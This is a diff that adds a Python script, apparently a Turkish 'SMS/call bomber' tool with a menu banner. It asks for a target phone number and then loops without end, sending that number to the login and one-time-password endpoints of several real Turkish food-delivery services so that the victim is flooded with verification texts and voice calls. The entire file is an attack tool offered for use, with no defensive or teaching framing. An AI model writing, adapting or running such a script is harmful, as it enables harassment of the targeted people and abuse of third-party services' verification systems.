@@ -1,0 +1,65 @@
+import requests
+import time
+import random
+import os
+
+def banner():
+    os.system("clear")
+    print("\033[1;31m" + "█" * 60)
+    print("     [!] YUSUF-QS21 ANA KOMUTA MERKEZI [!]")
+    print("          OPERASYON: BLACKOUT | VERSION: 2.0")
+    print("█" * 60 + "\033[0m")
+    print("\n\033[1;36m[1] SMS TAARRUZ (Fast Bomber)")
+    print("[2] SESLI ARAMA (Call Intelligence)")
+    print("[3] CIKIS (Sistemi Kapat)\033[0m")
+
+def sms_bomber(no):
+    servisler = [
+        "https://api.getir.com/v2/client/login",
+        "https://www.tiklagelsin.com/user/login",
+        "https://auth.yemeksepeti.com/user/v1/otp"
+    ]
+    print("\n\033[1;32m[*] SMS Paketleri Yukleniyor...\033[0m")
+    while True:
+        for url in servisler:
+            try:
+                op_id = random.randint(100000, 999999)
+                print(f"\033[1;37m[SMS-{op_id}] \033[1;31mPAKET GONDERILDI -> \033[1;32m{url.split('/')[2]}")
+                requests.post(url, json={"phone": "+90"+no, "mobile": "90"+no}, timeout=2)
+            except: pass
+        time.sleep(0.1)
+
+def call_bomber(no):
+    servisler = [
+        "https://api.getir.com/v2/client/login-call",
+        "https://auth.yemeksepeti.com/user/v1/voice-otp"
+    ]
+    print("\n\033[1;35m[*] Ses Kanallari Aciliyor...\033[0m")
+    while True:
+        for url in servisler:
+            try:
+                op_id = random.randint(200000, 800000)
+                print(f"\033[1;37m[VOICE-{op_id}] \033[1;31mARAMA SINYALI -> \033[1;35m{url.split('/')[2]}")
+                requests.post(url, json={"phone": "+90"+no, "call_me": True}, timeout=4)
+            except: pass
+        time.sleep(2)
+
+# ANA DONGU
+while True:
+    banner()
+    secim = input("\n\033[1;33m[?] ISLEM SECIN: \033[0m")
+    
+    if secim == "1":
+        no = input("\033[1;33m[?] HEDEF NUMARA (5xx...): \033[0m")
+        sms_bomber(no)
+    elif secim == "2":
+        no = input("\033[1;33m[?] HEDEF NUMARA (5xx...): \033[0m")
+        call_bomber(no)
+    elif secim == "3":
+        print("\033[1;31m[!] Sistemden Cikiliyor...\033[0m")
+        break
+    else:
+        print("\033[1;31m[!] Hatali Secim!\033[0m")
+        time.sleep(1)
+	
+
